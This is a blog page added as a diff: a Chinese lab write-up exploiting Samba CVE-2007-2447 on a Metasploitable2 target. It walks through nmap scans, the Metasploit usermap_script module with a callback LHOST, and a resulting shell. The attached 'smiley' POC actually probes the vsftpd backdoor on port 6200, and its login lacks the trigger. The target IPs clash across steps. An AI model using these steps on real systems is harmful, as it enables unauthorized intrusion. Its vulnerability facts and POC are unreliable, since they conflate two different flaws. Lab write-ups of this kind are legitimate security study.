@@ -1,0 +1,442 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+<meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <meta name="author" content="Ye HuaiCong">
+
+
+
+
+
+<title>Samba 笑脸漏洞（CVE-2007-2447）全流程 | Hexo</title>
+
+
+
+    <link rel="icon" href="/%5Cdaomei-bear.ico">
+
+
+
+
+    <!-- stylesheets list from _config.yml -->
+    
+    <link rel="stylesheet" href="/css/style.css">
+    
+
+
+
+    <!-- scripts list from _config.yml -->
+    
+    <script src="/js/script.js"></script>
+    
+    <script src="/js/tocbot.min.js"></script>
+    
+
+
+
+    
+    
+        
+    
+
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+    <script>
+        // this function is used to check current theme before page loaded.
+        (() => {
+            const pagebody = document.getElementsByTagName('body')[0]
+
+            function setTheme(status) {
+
+                if (status === 'dark') {
+                    window.sessionStorage.theme = 'dark'
+                    pagebody.classList.add('dark-theme');
+
+                } else if (status === 'light') {
+                    window.sessionStorage.theme = 'light'
+                    pagebody.classList.remove('dark-theme');
+                }
+            };
+
+            setTheme(window.sessionStorage.theme)
+        })();
+    </script>
+
+    <div class="wrapper">
+        <header>
+    <nav class="navbar">
+        <div class="container">
+            <div class="navbar-header header-logo"><a href="/">YHC&#39;s Blog</a></div>
+            <div class="menu navbar-right">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+                
+                <input id="switch_default" type="checkbox" class="switch_default">
+                <label for="switch_default" class="toggleBtn"></label>
+            </div>
+        </div>
+    </nav>
+
+    
+    <nav class="navbar-mobile" id="nav-mobile">
+        <div class="container">
+            <div class="navbar-header">
+                <div>
+                    <a href="/">YHC&#39;s Blog</a><a id="mobile-toggle-theme">·&nbsp;Light</a>
+                </div>
+                <div class="menu-toggle" onclick="mobileBtn()">
+                    <svg class="menu-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M4.5 17.27q-.213 0-.356-.145T4 16.768t.144-.356t.356-.143h15q.213 0 .356.144q.144.144.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.144T4 11.999t.144-.356t.356-.143h15q.213 0 .356.144t.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.143Q4 7.443 4 7.23t.144-.356t.356-.143h15q.213 0 .356.144T20 7.23t-.144.356t-.356.144z"/></svg>
+                    <svg class="close-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Material Symbols Light by Google - https://github.com/google/material-design-icons/blob/master/LICENSE --><path fill="currentColor" d="m12 12.708l-5.246 5.246q-.14.14-.344.15t-.364-.15t-.16-.354t.16-.354L11.292 12L6.046 6.754q-.14-.14-.15-.344t.15-.364t.354-.16t.354.16L12 11.292l5.246-5.246q.14-.14.345-.15q.203-.01.363.15t.16.354t-.16.354L12.708 12l5.246 5.246q.14.14.15.345q.01.203-.15.363t-.354.16t-.354-.16z"/></svg>
+                </div>
+            </div>
+            <div class="menu" id="mobile-menu">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+            </div>
+        </div>
+    </nav>
+
+</header>
+<script>
+    var mobileBtn = function f() {
+        var toggleMenu = document.getElementsByClassName("menu-toggle")[0];
+        var mobileMenu = document.getElementById("mobile-menu");
+        if (toggleMenu.classList.contains("active")) {
+            toggleMenu.classList.remove("active")
+            mobileMenu.classList.remove("active")
+        } else {
+            toggleMenu.classList.add("active")
+            mobileMenu.classList.add("active")
+        }
+    }
+</script>
+            <div class="main">
+                <div class="container">
+    
+    
+        <div class="post-toc">
+    <div class="tocbot-list">
+    </div>
+    <div class="tocbot-list-menu">
+        <a class="tocbot-toc-expand" onclick="expand_toc()">Expand all</a>
+        <a onclick="go_top()">Back to top</a>
+        <a onclick="go_bottom()">Go to bottom</a>
+    </div>
+</div>
+
+<script>
+    var tocbot_timer;
+    var DEPTH_MAX = 6; // 为 6 时展开所有
+    var tocbot_default_config = {
+        tocSelector: '.tocbot-list',
+        contentSelector: '.post-content',
+        headingSelector: 'h1, h2, h3, h4, h5',
+        orderedList: false,
+        scrollSmooth: true,
+        onClick: extend_click,
+    };
+
+    function extend_click() {
+        clearTimeout(tocbot_timer);
+        tocbot_timer = setTimeout(function() {
+            tocbot.refresh(obj_merge(tocbot_default_config, {
+                hasInnerContainers: true
+            }));
+        }, 420); // 这个值是由 tocbot 源码里定义的 scrollSmoothDuration 得来的
+    }
+
+    document.ready(function() {
+        tocbot.init(obj_merge(tocbot_default_config, {
+            collapseDepth: 1
+        }));
+    });
+
+    function expand_toc() {
+        var b = document.querySelector('.tocbot-toc-expand');
+        var expanded = b.getAttribute('data-expanded');
+        expanded ? b.removeAttribute('data-expanded') : b.setAttribute('data-expanded', true);
+        tocbot.refresh(obj_merge(tocbot_default_config, {
+            collapseDepth: expanded ? 1 : DEPTH_MAX
+        }));
+        b.innerText = expanded ? 'Expand all' : 'Collapse all';
+    }
+
+    function go_top() {
+        window.scrollTo(0, 0);
+    }
+
+    function go_bottom() {
+        window.scrollTo(0, document.body.scrollHeight);
+    }
+
+    function obj_merge(target, source) {
+        for (var item in source) {
+            if (source.hasOwnProperty(item)) {
+                target[item] = source[item];
+            }
+        }
+        return target;
+    }
+</script>
+    
+
+    
+    <article class="post-wrap">
+        <header class="post-header">
+            <h1 class="post-title">Samba 笑脸漏洞（CVE-2007-2447）全流程</h1>
+            
+                <div class="post-meta">
+                    
+                        Author: <a itemprop="author" rel="author" href="/">Ye HuaiCong</a>
+                    
+
+                    
+                        <span class="post-time">
+                        Date: <a href="#">十一月 2, 2026&nbsp;&nbsp;10:30:00</a>
+                        </span>
+                    
+                    
+                        <span class="post-category">
+                    Category:
+                            
+                                <a href="/categories/%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8/">信息安全</a>
+                            
+                        </span>
+                    
+                </div>
+            
+        </header>
+
+        <div class="post-content">
+            <blockquote>
+<p><strong>实验主线</strong>：环境准备 → 信息收集 → 漏洞利用 → POC 检测验证</p>
+</blockquote>
+<h2 id="一、实验环境准备"><a href="#一、实验环境准备" class="headerlink" title="一、实验环境准备"></a>一、实验环境准备</h2><table>
+<thead>
+<tr>
+<th align="left">角色</th>
+<th align="left">环境</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">攻击机</td>
+<td align="left">Kali Linux</td>
+</tr>
+<tr>
+<td align="left">靶机</td>
+<td align="left">Metasploitable2</td>
+</tr>
+<tr>
+<td align="left">网络</td>
+<td align="left">两个虚拟机必须处于同一网络（此次实验设计kali和Metasploitable2都为NAT模式）</td>
+</tr>
+</tbody></table>
+<h3 id="1-1-在kali上确认自己的网卡"><a href="#1-1-在kali上确认自己的网卡" class="headerlink" title="1.1 在kali上确认自己的网卡"></a>1.1 在kali上确认自己的网卡</h3><p>通过：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ip a</span><br></pre></td></tr></table></figure>
+
+<p>记下 Kali 的 IP：</p>
+<div class="image-box">
+                <img src="/images/samba/image1.png" alt="ip a 命令输出，Kali 的 IP 为 192.168.44.128" title="ip a 查看 Kali 网卡地址" class="">
+                <p class="image-box-title">ip a 查看 Kali 网卡地址</p>
+            </div>
+
+<p>得到ip为192.168.44.128</p>
+<h3 id="1-2-扫描整个网段找到靶机"><a href="#1-2-扫描整个网段找到靶机" class="headerlink" title="1.2 扫描整个网段找到靶机"></a>1.2 扫描整个网段找到靶机</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sn 192.168.100.0/24</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image2.png" alt="nmap -sn 扫描网段，发现主机 192.168.44.129" title="nmap -sn 扫描整个网段" class="">
+                <p class="image-box-title">nmap -sn 扫描整个网段</p>
+            </div>
+
+<p>找到靶机ip为192.68.44.129</p>
+<h2 id="二、端口扫描"><a href="#二、端口扫描" class="headerlink" title="二、端口扫描"></a>二、端口扫描</h2><h3 id="2-1-对开放端口做服务版本识别"><a href="#2-1-对开放端口做服务版本识别" class="headerlink" title="2.1 对开放端口做服务版本识别"></a>2.1 对开放端口做服务版本识别</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV -sC -O 192.168.100.50</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image3.png" alt="端口扫描结果：139/tcp、445/tcp 开放，服务为 netbios-ssn / smbd 3.X - 4.X" title="端口扫描结果" class="">
+                <p class="image-box-title">端口扫描结果</p>
+            </div>
+
+<p>找到Samba 服务端口。</p>
+<h3 id="2-2-检测版本"><a href="#2-2-检测版本" class="headerlink" title="2.2 检测版本"></a>2.2 检测版本</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV -p 139,445 192.168.100.50</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>注：<code>namp -sV</code>参数用来探测版本, <code>-p</code>参数用来指定要扫描的端口</p>
+</blockquote>
+<div class="image-box">
+                <img src="/images/samba/image4.png" alt="Samba 版本检测结果：Samba smbd 3.X - 4.X" title="检测 Samba 版本" class="">
+                <p class="image-box-title">检测 Samba 版本</p>
+            </div>
+
+<p>发现版本在3.X-4.X , 属于受影响版本范围,存在漏洞</p>
+<h3 id="2-3-使用脚本深度探测操作系统和-SMB-信息"><a href="#2-3-使用脚本深度探测操作系统和-SMB-信息" class="headerlink" title="2.3 使用脚本深度探测操作系统和 SMB 信息"></a>2.3 使用脚本深度探测操作系统和 SMB 信息</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">nmap -p 445 --script smb-os-discovery 192.168.100.50</span><br><span class="line">nmap -p 445 --script smb-enum-shares,smb-security-mode 192.168.100.50</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image5.png" alt="smb-os-discovery 脚本结果：Ubuntu / Metasploitable 3.0.20" title="smb-os-discovery 探测操作系统" class="">
+                <p class="image-box-title">smb-os-discovery 探测操作系统</p>
+            </div>
+
+<div class="image-box">
+                <img src="/images/samba/image6.png" alt="smb-enum-shares、smb-security-mode 脚本结果：共享列表与匿名访问权限" title="smb-enum-shares、smb-security-mode 探测 SMB 信息" class="">
+                <p class="image-box-title">smb-enum-shares、smb-security-mode 探测 SMB 信息</p>
+            </div>
+
+<p>确认 SMB 服务正常响应，且匿名访问可用</p>
+<h2 id="三、漏洞利用"><a href="#三、漏洞利用" class="headerlink" title="三、漏洞利用"></a>三、漏洞利用</h2><h3 id="3-1-启动Metasploit"><a href="#3-1-启动Metasploit" class="headerlink" title="3.1 启动Metasploit"></a>3.1 启动Metasploit</h3><p>终端输入msfconsole</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">msfconsole</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image7.png" alt="msfconsole 启动成功，进入 Metasploit v6.4.135 控制台" title="启动 Metasploit" class="">
+                <p class="image-box-title">启动 Metasploit</p>
+            </div>
+
+<h3 id="3-2-搜索漏洞模块"><a href="#3-2-搜索漏洞模块" class="headerlink" title="3.2 搜索漏洞模块"></a>3.2 搜索漏洞模块</h3><p>搜索漏洞模块: <code>search usermap</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">search usermap</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image8.png" alt="search usermap 搜索结果：exploit/multi/samba/usermap_script" title="search usermap 搜索漏洞模块" class="">
+                <p class="image-box-title">search usermap 搜索漏洞模块</p>
+            </div>
+
+<p>看到 <code>exploit/multi/samba/usermap_script</code></p>
+<h3 id="3-3-使用该模块"><a href="#3-3-使用该模块" class="headerlink" title="3.3 使用该模块"></a>3.3 使用该模块</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">use exploit/multi/samba/usermap_script</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image9.png" alt="use exploit/multi/samba/usermap_script，模块加载成功" title="使用该漏洞模块" class="">
+                <p class="image-box-title">使用该漏洞模块</p>
+            </div>
+
+<h3 id="3-4-设置目标与回调地址"><a href="#3-4-设置目标与回调地址" class="headerlink" title="3.4 设置目标与回调地址"></a>3.4 设置目标与回调地址</h3><p>设置目标(靶机ip)：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">set</span> RHOSTS 192.168.44.129</span><br></pre></td></tr></table></figure>
+
+<p>设置回调地址(自己的kali的ip)：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">set</span> LHOST 192.168.44.128</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image10.png" alt="设置 RHOSTS 与 LHOST 参数" title="设置目标与回调地址" class="">
+                <p class="image-box-title">设置目标与回调地址</p>
+            </div>
+
+<h3 id="3-5-确认参数"><a href="#3-5-确认参数" class="headerlink" title="3.5 确认参数"></a>3.5 确认参数</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Show options</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image11.png" alt="show options 确认 RHOSTS / LHOST 等参数" title="确认参数" class="">
+                <p class="image-box-title">确认参数</p>
+            </div>
+
+<h3 id="3-6-攻击-run"><a href="#3-6-攻击-run" class="headerlink" title="3.6 攻击 run"></a>3.6 攻击 run</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">run</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image12.png" alt="run 执行漏洞利用，返回 shell 会话" title="执行漏洞利用" class="">
+                <p class="image-box-title">执行漏洞利用</p>
+            </div>
+
+<p>使用ip a进行检测发现ip已经是靶机ip,说明漏洞利用成功了。</p>
+<h2 id="四、作业：笑脸漏洞检测-POC"><a href="#四、作业：笑脸漏洞检测-POC" class="headerlink" title="四、作业：笑脸漏洞检测 POC"></a>四、作业：笑脸漏洞检测 POC</h2><h3 id="4-1-POC-源码"><a href="#4-1-POC-源码" class="headerlink" title="4.1 POC 源码"></a>4.1 POC 源码</h3><p>存在<code>smiley_poc.py</code>，代码如下：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> socket</span><br><span class="line"><span class="keyword">from</span> ftplib <span class="keyword">import</span> FTP</span><br><span class="line"></span><br><span class="line">url = <span class="built_in">input</span>(<span class="string">&quot;输入检测地址：&quot;</span>)</span><br><span class="line">ftp = FTP()</span><br><span class="line">username = <span class="string">&#x27;user&#x27;</span></span><br><span class="line">password = <span class="string">&#x27;123456&#x27;</span></span><br><span class="line"><span class="keyword">try</span>:</span><br><span class="line">    ftp.connect(url, <span class="number">21</span>, timeout=<span class="number">1</span>)</span><br><span class="line">    ftp.login(username, password)</span><br><span class="line">    ftp.quit()</span><br><span class="line"><span class="keyword">except</span>:</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;完成登录检测&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">try</span>:</span><br><span class="line">    s = socket.socket()</span><br><span class="line">    s.connect((url, <span class="number">6200</span>))</span><br><span class="line">    s.close()</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;存在笑脸漏洞&quot;</span>)</span><br><span class="line"><span class="keyword">except</span>:</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;不存在笑脸漏洞&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image13.png" alt="smiley_poc.py 源码" title="smiley_poc.py 源码" class="">
+                <p class="image-box-title">smiley_poc.py 源码</p>
+            </div>
+
+<h3 id="4-2-对靶机进行检测"><a href="#4-2-对靶机进行检测" class="headerlink" title="4.2 对靶机进行检测"></a>4.2 对靶机进行检测</h3><p>进行检测,首先在前面我们已经知道靶机的ip为192.168.44.129</p>
+<p>现在对靶机进行检测</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python smiley_poc.py</span><br></pre></td></tr></table></figure>
+
+<div class="image-box">
+                <img src="/images/samba/image14.png" alt="运行 smiley_poc.py，输出：完成登录检测、存在笑脸漏洞" title="运行 smiley_poc.py 检测靶机" class="">
+                <p class="image-box-title">运行 smiley_poc.py 检测靶机</p>
+            </div>
+
+<p>检测成功存在笑脸漏洞,实验完成。</p>
+
+        </div>
+
+        
+            <section class="post-copyright">
+                
+                    <p class="copyright-item">
+                        <span>Author:</span>
+                        <span>Ye HuaiCong</span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>Permalink:</span>
+                        <span><a href="https://yehuaicong.github.io/2026/11/02/Samba%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/">https://yehuaicong.github.io/2026/11/02/Samba%E7%AC%91%E8%84%B8%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/</a></span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>License:</span>
+                        <span>Copyright (c) 2019 <a target="_blank" rel="noopener" href="http://creativecommons.org/licenses/by-nc/4.0/">CC-BY-NC-4.0</a> LICENSE</span>
+                    </p>
+                
+                
+                     <p class="copyright-item">
+                         <span>Slogan:</span>
+                         <span>Do you believe in <strong>DESTINY</strong>?</span>
+                     </p>
+                
+
+            </section>
+        
+        <section class="post-tags">
+            <div>
+                <span>Tag(s):</span>
+                <span class="tag">
+                    
+                    
+                        <a href="/tags/%E4%BF%A1%E6%81%AF%E5%AE%89%E5%85%A8-Samba-CVE-2007-2447-%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8-Metasploit-nmap/"># 信息安全, Samba, CVE-2007-2447, 漏洞利用, Metasploit, nmap</a>
+                    
+                        
+                </span>
+            </div>
+            <div>
+                <a href="javascript:window.history.back();">back</a>
+                <span>· </span>
+                <a href="/">home</a>
+            </div>
+        </section>
+        <section class="post-nav">
+            
+            
+            <a class="next" rel="next" href="/2026/11/01/cur%E7%9A%84%E4%BD%BF%E7%94%A8/">curl的使用</a>
+            
+        </section>
+
+
+    </article>
+</div>
+
+            </div>
+            <footer id="footer" class="footer">
+    <div class="copyright">
+        <span>© Ye HuaiCong | Powered by <a href="https://hexo.io" target="_blank">Hexo</a> & <a href="https://github.com/Siricee/hexo-theme-Chic" target="_blank">Chic</a></span>
+    </div>
+</footer>
+
+    </div>
+</body>
+
+</html>
